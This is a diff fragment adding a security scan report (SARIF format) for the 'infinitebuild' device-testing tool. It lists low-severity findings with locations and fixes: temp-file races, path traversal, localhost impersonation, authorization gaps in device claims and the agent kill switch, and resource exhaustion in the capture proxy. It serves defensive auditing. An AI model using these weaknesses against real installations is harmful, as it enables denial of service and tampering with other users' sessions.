+            "severity": "low",
+            "confidence": "medium",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "insecure-temp-file",
+          "level": "note",
+          "message": {
+            "text": "AVD emulator log file opened at a predictable path in the shared temp directory. Truncates or overwrites a file the victim can write, and the log content can be read if the attacker pre-created the file. Missing control: The file is not created exclusively (O_EXCL / O_NOFOLLOW), and not in a private per-user directory. Fix: Write the logs under ~/.infinitebuild (mode 0700), or create them with O_CREAT|O_EXCL|O_NOFOLLOW."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/backends.py"
+                },
+                "region": {
+                  "startLine": 369
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "b5a796cf419ff6d9b3010b87aa0aad02"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "medium",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "path-traversal",
+          "level": "note",
+          "message": {
+            "text": "find_tests accepts absolute, '..' and glob paths outside the project root. Test files from folders outside those that policy `projects:` allows are read and run. Missing control: No check that the resolved path stays under root. The policy's folder check (policy.py:370) does not look at the `what` argument. Fix: Resolve p and the glob results and keep only those for which p.resolve().is_relative_to(root.resolve()) holds."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/easy.py"
+                },
+                "region": {
+                  "startLine": 136
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "aa7711f86ff5c01a9ca45bc959726364"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "medium",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "local-impersonation",
+          "level": "note",
+          "message": {
+            "text": "Mac app opens whatever listens on localhost:8787 when the port is already taken. The InfiniteBuild window shows attacker-controlled content that can ask for dashboard logins or show false device state. Missing control: The app does not check that the listener is its own dashboard (for example a per-launch secret or a process-ownership check). Fix: Treat an occupied port as an error unless the listener proves it is this user's dashboard (for example a token from ~/.infinitebuild read by both)."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/macapp.py"
+                },
+                "region": {
+                  "startLine": 66
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "492e4e129559d17ea3ed758c8099679e"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "medium",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "authorization",
+          "level": "note",
+          "message": {
+            "text": "Network/mock/payment tools and fleet_resume/fleet_down ignore device claims when given 'all'. One session can mock, throttle, cut off or stop devices that another session has claimed, which corrupts that session's test results. Missing control: These paths do not resolve 'all' through the claims-aware selector. Fix: Resolve every device selector, including 'all', with fleet.devices() and pass explicit serials to network.set_conditions/add_mock/payment_outcome/resume."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/mcp_server.py"
+                },
+                "region": {
+                  "startLine": 670
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "c630d853446a52fbbf4aa67cb1acea0b"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "medium",
+            "security-severity": "3.0",
+            "second_check": "not-security"
+          }
+        },
+        {
+          "ruleId": "resource-exhaustion",
+          "level": "note",
+          "message": {
+            "text": "Capture proxy decompresses whole bodies and runs caller regexes on its shared event loop. A decompression bomb or a catastrophic-backtracking pattern can exhaust memory or block the shared proxy, which cuts off network and capture for every device until it is restarted. Missing control: There is no cap on decoded size (no streaming or limit before decoding), and the mock regex has no complexity or time limit. Fix: Decode at most MAX_BODY bytes incrementally (or skip decoding above a raw/declared size), and validate mock patterns (length limit, or re2 / regex with timeout)."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/mitm_addon.py"
+                },
+                "region": {
+                  "startLine": 32
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "d4f82d7d7fe7729dde98682bff041b6a"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "medium",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "authorization",
+          "level": "note",
+          "message": {
+            "text": "Observe-scope (read-only) token can freeze every agent, and any caller can use up the shared global rate budget. A read-only token repeatedly stops every agent and job, local stdio sessions included, until a person intervenes (denial of service). Missing control: The kill-switch state change and the tripwire and rate budgets are not limited to the caller's scope or identity. Fix: Give freeze_agents 'control' scope (or make it freeze only the calling token), and count tripwire hits and rate budgets per caller scope or token. For a token, the response to repeated denied calls should be to revoke or lock that token, not to freeze globally. Inferred step: the freeze_agents tool calls policy.freeze."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/policy.py"
+                },
+                "region": {
+                  "startLine": 55
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "9e6a4fc25cdb5da6a512d503777e0641"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "medium",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "resource-exhaustion",
+          "level": "note",
+          "message": {
+            "text": "No bound on `repeat` or job runtime lets one control token hold all job slots and devices. Two requests stop every other client's jobs from running until a person freezes InfiniteBuild. Missing control: There is no cap on repeat and no per-job time limit. Fix: Clamp repeat (for example to 20) and add a per-job deadline in Jobs._run."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/server.py"
+                },
+                "region": {
+                  "startLine": 432
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "e68f7072c680b19547c4895d52f79e6b"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "medium",
+            "security-severity": "3.0",
+            "second_check": "refuted"
+          }
+        }
+      ]
+    }
+  ]
+}
